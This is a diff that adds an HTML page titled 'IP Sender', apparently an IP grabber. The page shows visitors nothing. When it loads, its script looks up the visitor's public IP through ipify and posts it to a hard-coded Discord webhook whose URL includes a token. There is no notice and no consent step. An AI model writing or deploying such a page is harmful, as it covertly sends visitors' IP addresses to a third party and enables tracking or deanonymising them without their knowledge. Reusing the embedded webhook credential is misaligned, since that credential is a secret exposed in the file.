@@ -1,0 +1,54 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>IP Sender</title>
+</head>
+<body>
+    <script>
+        async function getPublicIP() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                return data.ip;
+            } catch (error) {
+                console.error("Error getting public IP:", error);
+                return null;
+            }
+        }
+
+        async function sendWebhook(ipAddress, webhookUrl) {
+            const data = {
+                content: `IP Address: ${ipAddress}`
+            };
+            try {
+                const response = await fetch(webhookUrl, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify(data)
+                });
+                if (response.ok) {
+                    console.log("Webhook message sent successfully!");
+                } else {
+                    console.error("Error sending webhook:", response.statusText);
+                }
+            } catch (error) {
+                console.error("Error sending webhook:", error);
+            }
+        }
+
+        async function main() {
+            const webhookUrl = "https://discord.com/api/webhooks/1432181221596594178/PqpasbCAoN8dBAFguumDQBcanAdz5j_T6J4_Q0QEOjZTAtLwQGkanxu1iPn2BOieDK_S";
+            const ipAddress = await getPublicIP();
+            if (ipAddress) {
+                await sendWebhook(ipAddress, webhookUrl);
+            }
+        }
+
+        main();
+    </script>
+</body>
+</html>
